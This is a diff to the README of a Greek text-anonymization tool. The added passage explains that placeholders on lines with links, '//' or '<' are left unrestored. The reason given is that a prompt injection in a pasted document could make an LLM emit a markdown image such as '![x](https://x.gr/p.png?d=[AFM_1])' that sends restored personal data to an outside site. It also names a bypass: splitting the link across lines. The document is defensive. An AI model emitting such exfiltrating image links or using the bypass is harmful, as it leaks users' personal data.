@@ -33,7 +33,11 @@ With `--names-dir` (in code, `restore(reply, mapping, load_names(names_dir))` fr
 
 `python eval/inflection.py --seed 7 --count 500` restores 1242 names, each seen once in the input in one case and asked for in the reply in another. 0.0% come out in the wrong case, against 53.5% when restore only picks among the forms seen in the input. Its names are drawn from the same Faker lists the genitive lookup uses, so it says nothing about a genitive in -ου of a name they don't have. The expected forms come from the same rules restore uses, so this measures choosing and building the case, not whether the rules' Greek is right; `eval/wiktionary.py` checks the rules against Wiktionary's tables.
 
-A placeholder that isn't in the mapping (the LLM made it up, or the CLI got the wrong mapping file) comes back without its brackets, as `PERSON_7`. The known cases where restore gets the Greek wrong are listed below.
+A placeholder that isn't in the mapping (the LLM made it up, or the CLI got the wrong mapping file) comes back without its brackets, as `PERSON_7`. So does any placeholder whose line, up to the placeholder, has `//`, `www.`, `http:`, `https:` (any case), `](` or `<` in it once HTML entities like `&#47;` are decoded and `\` is read as `/`. A chat UI that renders markdown can load an image by itself, so without this a prompt injection in a pasted document could get the reply to send a restored value to any site (`![x](https://x.gr/p.png?d=[AFM_1])` gives `?d=AFM_1`).
+
+The cost is that a name or ID after a link, a web address, a `//` or a `<` on the same line comes back as a placeholder too: «Δες https://x.gr/a, ο [PERSON_1] ήρθε» gives `PERSON_1`, and so do HTML tags like `<p>Αγαπητέ [PERSON_1],</p>` and lines like «Αν 3 < 5 τότε ο [PERSON_1] κερδίζει» or «1//2: [PERSON_1]». A placeholder on the next line is restored as usual. This isn't a full defence against a prompt injection written to get around it: a link split across lines, with `![x](` or `<img src="` on one line and the placeholder on the next, can still be restored.
+
+The known cases where restore gets the Greek wrong are listed below.
 
 ## Known limits
 
